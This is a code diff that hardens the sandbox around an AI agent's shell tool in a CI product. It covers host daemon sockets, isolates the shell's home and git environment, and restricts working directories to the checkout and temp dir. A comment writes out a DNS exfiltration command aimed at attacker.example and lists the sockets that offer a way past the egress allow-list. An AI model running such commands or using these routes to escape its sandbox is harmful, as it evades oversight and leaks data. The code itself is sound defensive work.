@@ -3,9 +3,9 @@
 // with `pnpm docs:security`)
 import { type ChildProcess, type StdioOptions, spawn, spawnSync } from "node:child_process";
 import { randomUUID } from "node:crypto";
-import { closeSync, openSync, writeFileSync } from "node:fs";
+import { closeSync, openSync, realpathSync, writeFileSync } from "node:fs";
 import { constants as osConstants, userInfo } from "node:os";
-import { join } from "node:path";
+import { join, resolve } from "node:path";
 import { setTimeout as sleep } from "node:timers/promises";
 import { errorMessage } from "@infraweaver-io/core/errors";
 import { packageManagerBinDir } from "@infraweaver-io/core/packageManager";
@@ -14,15 +14,20 @@ import {
   actionRootDirs,
   configSealPaths,
   harnessAssets,
+  homeSealCommands,
   prepareConfigSeal,
+  reenterCommand,
   sealCommands,
   shSingleQuote,
   tempDirPathEntries,
+  toolInstallDirs,
+  within,
   writablePathDirs,
 } from "#app/mcp/sandboxSeal";
 import type { ToolContext } from "#app/mcp/server";
 import { execute, tool } from "#app/mcp/shared";
 import { shellEnv } from "#app/mcp/shellEnv";
+import { shellHomeEnv } from "#app/mcp/shellHome";
 import {
   announceOpenShellNetwork,
   egressSocketPath,
@@ -33,8 +38,9 @@ import {
   shellProxyEnv,
 } from "#app/mcp/shellNetwork";
 import { getTempDir, readTempDir } from "#app/utils/env";
+import { isolatedGitEnv } from "#app/utils/gitExec";
 import { log } from "#app/utils/log";
-import { runnerEnv } from "#app/utils/processEnv";
+import { liveEnv, runnerEnv } from "#app/utils/processEnv";
 import { TRUSTED_PATH, trustedBinary } from "#app/utils/trustedBinary";
 
 export const ShellParams = type({
@@ -225,9 +231,44 @@ const CONTAINER_SOCKETS = [
 
 function socketCleanup(bins: { mount: string }): string {
   const mount = shSingleQuote(bins.mount);
-  return CONTAINER_SOCKETS.map((path) => `${mount} --bind /dev/null ${path} 2>/dev/null;`).join(
-    " ",
-  );
+  return [
+    ...CONTAINER_SOCKETS.map((path) => `${mount} --bind /dev/null ${path} 2>/dev/null;`),
+    hostDaemonSocketCleanup(mount),
+  ].join(" ");
+}
+
+// the other host daemons whose unix sockets are reachable from the shell. A unix socket
+// belongs to the filesystem, not to a network namespace, so the shell's own network
+// namespace (see shellNetwork.ts) does not cut it off from them, and each is a way past
+// the egress allow-list or off the runner:
+//
+//   - systemd-resolved's varlink socket (`/run/systemd/resolve/io.systemd.Resolve`, world
+//     connectable on Ubuntu runners): `resolvectl query <data>.attacker.example` makes the
+//     HOST's resolver ask the attacker's name server, DNS exfiltration the proxy never sees
+//   - the D-Bus system bus (`/run/dbus/system_bus_socket`) and the per-user buses and
+//     private systemd sockets under `/run/user`, which reach resolved, systemd and
+//     whatever else the host registered there
+//   - `/run/systemd/private` and the journal sockets, the rest of what is under
+//     `/run/systemd`
+//   - nscd (`/var/run/nscd/socket`, `/run/nscd/socket`), which resolves host names for
+//     any client that asks
+//
+// every socket found under those directories is covered with /dev/null, the way the
+// container sockets above are, so connecting fails. Only sockets are covered: the stub
+// resolver config under `/run/systemd/resolve` stays readable, because a shell that keeps
+// the host's network (`shell_network: open`) still resolves names through it. Silent when
+// a directory is missing; `globstar` does not follow symlinks.
+const HOST_DAEMON_SOCKET_DIRS = [
+  "/run/systemd",
+  "/run/dbus",
+  "/run/nscd",
+  "/var/run/nscd",
+  "/run/user",
+];
+
+function hostDaemonSocketCleanup(mount: string): string {
+  const globs = HOST_DAEMON_SOCKET_DIRS.map((dir) => `${dir}/**`).join(" ");
+  return `shopt -s nullglob globstar; for s in ${globs}; do [ -S "$s" ] && ${mount} --bind /dev/null "$s" 2>/dev/null; done; shopt -u nullglob globstar;`;
 }
 
 // extend the mount-namespace isolation that PROC_CLEANUP and SOCKET_CLEANUP
@@ -323,6 +364,10 @@ function buildFsMounts(repoDir: string, bins: { mount: string }): string {
         ]
       : []),
     ...writablePathDirs(runnerEnv.PATH, workspaces),
+    ...toolInstallDirs(
+      { PIPX_HOME: runnerEnv.PIPX_HOME, PIPX_BIN_DIR: runnerEnv.PIPX_BIN_DIR },
+      workspaces,
+    ),
     ...actionRootDirs(runnerEnv.GITHUB_ACTION_PATH, process.argv[1], workspaces),
   ];
   return [
@@ -330,6 +375,8 @@ function buildFsMounts(repoDir: string, bins: { mount: string }): string {
     `${mount} -t tmpfs tmpfs /var/lib/infraweaver 2>/dev/null;`,
     `[ -n "$RUNNER_TEMP" ] && [ -d "$RUNNER_TEMP/_runner_file_commands" ] && ${mount} -t tmpfs tmpfs "$RUNNER_TEMP/_runner_file_commands" 2>/dev/null;`,
     sealCommands(sealed, bins.mount),
+    // after the seals, so the read-only mounts below the home survive in its copy
+    homeSealCommands(runnerEnv.HOME, workspaces, bins.mount),
   ]
     .filter(Boolean)
     .join(" ");
@@ -354,6 +401,7 @@ export function resolveRepoRoot(): string {
   try {
     _repoRoot = spawnSync("git", ["rev-parse", "--show-toplevel"], {
       cwd: process.cwd(),
+      env: { ...liveEnv(), ...isolatedGitEnv() },
       stdio: ["ignore", "pipe", "ignore"],
       encoding: "utf-8",
     }).stdout?.trim();
@@ -401,12 +449,19 @@ function sandboxInvocation(
     env: Record<string, string | undefined>;
     /** the checkout's root: its `.git` and the other sealed paths are mounted read-only. Omit to mount nothing. */
     repoDir?: string | undefined;
+    /**
+     * the directory the command starts in. With `repoDir` it is entered again after the
+     * seal, so a relative path from it reaches the sealed mounts (see `reenterCommand`).
+     */
+    cwd?: string | undefined;
     timeoutMs?: number | undefined;
     socketPath?: string | undefined;
   },
 ): SandboxInvocation {
   const net = params.socketPath !== undefined;
-  const env = net ? { ...params.env, ...shellProxyEnv() } : params.env;
+  // the shell's own home, never the runner's (see shellHome.ts)
+  const withHome = { ...params.env, ...shellHomeEnv() };
+  const env = net ? { ...withHome, ...shellProxyEnv() } : withHome;
   const netFlag = net ? ["--net"] : [];
 
   // Every program is run by absolute path from a root-controlled directory, and the part
@@ -423,7 +478,13 @@ function sandboxInvocation(
   const root = bins as Record<(typeof SUDO_UNSHARE_PROGRAMS)[number], string>;
   const fsMounts = params.repoDir === undefined ? "" : buildFsMounts(params.repoDir, root);
   const rootPath = `export PATH=${shSingleQuote(TRUSTED_PATH)};`;
-  const setup = `${rootPath} ${procCleanup(root)} ${socketCleanup(root)} ${fsMounts}`;
+  // the mounts above are made over paths the shell may already be standing in: go back
+  // in through them, before the privilege drop, or a relative path skips every seal
+  const reenter =
+    params.repoDir === undefined || params.cwd === undefined
+      ? ""
+      : reenterCommand(resolve(params.cwd));
+  const setup = `${rootPath} ${procCleanup(root)} ${socketCleanup(root)} ${fsMounts} ${reenter}`;
   // biome-ignore lint/suspicious/noTemplateCurlyInString: we need to restore the PATH variable
   const pathRestore = 'export PATH="${SANDBOX_PATH:-$PATH}"; ';
   const sandboxPath = env.PATH ?? "";
@@ -601,6 +662,7 @@ function spawnShell(params: SpawnParams): ChildProcess {
     command: params.command,
     env: params.env,
     repoDir: repoRoot,
+    cwd: params.cwd,
     timeoutMs: params.timeoutMs,
     socketPath,
   });
@@ -753,6 +815,39 @@ function isGitCommand(command: string): boolean {
   return GIT_INVOCATION.test(command.trim());
 }
 
+/**
+ * The directory a shell command starts in: `requested` when the agent named one, else the
+ * engine's own working directory. The agent chooses `working_directory`, so it must name a
+ * place the shell is meant to work in: the checkout, or the run's temp dir. Anything else
+ * (the runner's home, `/etc`, the action's own tree) is refused. Symlinks are resolved
+ * first, so a link inside the checkout that points out of it is refused too, and the
+ * command starts in the real path.
+ */
+export function resolveShellWorkingDirectory(requested: string | undefined): string {
+  if (requested === undefined) return process.cwd();
+  let real: string;
+  try {
+    real = realpathSync(resolve(requested));
+  } catch {
+    throw new Error(`working_directory ${requested} does not exist`);
+  }
+  const allowed = [resolveRepoRoot(), readTempDir()].flatMap((root) => {
+    if (!root) return [];
+    try {
+      return [realpathSync(root)];
+    } catch {
+      return [];
+    }
+  });
+  if (!allowed.some((root) => within(real, root))) {
+    throw new Error(
+      `working_directory ${requested} is outside the repository and the run's temp directory; ` +
+        "the shell only works inside them",
+    );
+  }
+  return real;
+}
+
 export function ShellTool(ctx: ToolContext) {
   return tool({
     name: "shell",
@@ -784,7 +879,7 @@ Do NOT use this tool for git commands — use the dedicated git tools instead.`,
       }
 
       const timeout = resolveShellTimeout(params.timeout);
-      const cwd = params.working_directory ?? process.cwd();
+      const cwd = resolveShellWorkingDirectory(params.working_directory);
       // "enabled" widens the command surface, not credential access: inherit
       // still denies secret-bearing names, so no shell mode exposes a secret, and
       // `shellEnv` also strips every GitHub and registry token by name.
